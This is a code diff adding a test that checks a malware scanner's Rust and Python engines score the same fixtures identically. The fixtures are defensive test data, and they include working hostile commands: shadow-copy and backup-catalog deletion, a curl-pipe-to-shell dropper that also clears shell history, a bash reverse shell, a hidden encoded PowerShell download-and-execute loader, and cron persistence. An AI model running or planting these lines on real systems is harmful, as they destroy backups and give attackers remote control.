@@ -60,3 +60,43 @@ def test_same_hash_verdicts_as_python(tmp_path):
     # Python also has YARA and heuristics, so it can only score higher, never lower.
     for name in rs_map:
         assert py_map[name]["score"] >= rs_map[name]["score"], name
+
+
+SAMPLES = {
+    # name: content. Kinds: script, text, source, binary. No PE/ELF/ZIP/OLE (Python-only deep analysis).
+    "wipe.bat": b"vssadmin delete shadows /all /quiet\r\nwbadmin delete catalog -quiet\r\n",
+    "dropper.sh": b"#!/bin/sh\ncurl -s http://example.invalid/x | sh\nchmod +x /tmp/x\nhistory -c\n",
+    "rev": b"#!/bin/bash\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n",
+    "loader.ps1": b"powershell -nop -w hidden -enc SQBFAFgA\nIEX (New-Object Net.WebClient)\n",
+    "README.md": b"Ransomware runs vssadmin delete shadows; see /dev/tcp/ and stratum+tcp:// examples.\n",
+    "note.txt": b"Your files have been encrypted! Send bitcoin to decrypt them.\n",
+    "notes.md": b"your files have been encrypted, pay bitcoin to decrypt\n",
+    "invoice.pdf.exe": b"plain text that is not a program\n",
+    "miner.conf": b"pool = stratum+tcp://pool.example.invalid:3333\n",
+    "cron.txt": b"echo '* * * * * /tmp/x' | crontab -\nsystemctl enable evil\n",
+    "blob.bin": bytes(range(256)) * 4,
+    "clean.py": b"print('hello')\n",
+    "eicar.com": EICAR,
+}
+
+
+def test_same_scores_for_scripts_text_and_yara(tmp_path):
+    home = tmp_path / "home"
+    home.mkdir()
+    data = tmp_path / "samples"
+    data.mkdir()
+    for name, body in SAMPLES.items():
+        (data / name).write_bytes(body)
+    rc_rs, rs = _run([str(WG), "scan", str(data), "--json", "--all", "-j", "4"], home)
+    rc_py, py = _run([sys.executable, "-m", "waregone", "scan", str(data), "--json", "--all"], home)
+    assert rc_rs == rc_py == 1
+    rs_map = {Path(f["path"]).name: f for f in rs}
+    py_map = {Path(f["path"]).name: f for f in py}
+    assert rs_map.keys() == py_map.keys() == SAMPLES.keys()
+    for name in SAMPLES:
+        r, p = rs_map[name], py_map[name]
+        assert r["details"]["kind"] == p["details"]["kind"], name
+        assert r["score"] == p["score"], (name, r["reasons"], p["reasons"])
+        assert r["verdict"] == p["verdict"], name
+        assert sorted(r["reasons"]) == sorted(p["reasons"]), name
+        assert sorted(r["engine_hits"].get("yara", [])) == sorted(p["engine_hits"].get("yara", [])), name
